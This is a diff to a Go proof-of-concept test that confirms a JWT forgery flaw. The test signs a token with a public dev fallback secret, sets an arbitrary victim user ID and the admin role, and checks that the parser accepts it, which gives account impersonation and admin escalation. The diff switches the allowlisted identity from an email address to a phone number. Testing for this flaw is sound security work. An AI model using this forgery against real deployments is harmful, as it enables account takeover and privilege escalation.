@@ -22,7 +22,7 @@ func TestPoC_JWTForgeryWithDevSecret(t *testing.T) {
 	forged, err := IssueJWT(
 		devFallbackSecret,
 		"000000000000000000000000", // any victim user ObjectID
-		"terkrub9@gmail.com",       // an allowlisted ADMIN_EMAILS address
+		"+66811112222",             // an allowlisted ADMIN_PHONES number
 		"admin",
 		24*time.Hour,
 	)
@@ -36,12 +36,12 @@ func TestPoC_JWTForgeryWithDevSecret(t *testing.T) {
 		t.Fatalf("EXPECTED FORGED TOKEN TO BE ACCEPTED, got error: %v", err)
 	}
 
-	if claims.Email != "terkrub9@gmail.com" || claims.UserID != "000000000000000000000000" {
+	if claims.Phone != "+66811112222" || claims.UserID != "000000000000000000000000" {
 		t.Fatalf("forged claims not preserved: %+v", claims)
 	}
 
 	t.Logf("VULNERABILITY CONFIRMED: a token forged with the public fallback secret %q "+
-		"is accepted by ParseJWT with uid=%s email=%s role=%s — full account impersonation + "+
+		"is accepted by ParseJWT with uid=%s phone=%s role=%s — full account impersonation + "+
 		"admin escalation on any instance running with the dev fallback secret.",
-		devFallbackSecret, claims.UserID, claims.Email, claims.Role)
+		devFallbackSecret, claims.UserID, claims.Phone, claims.Role)
 }
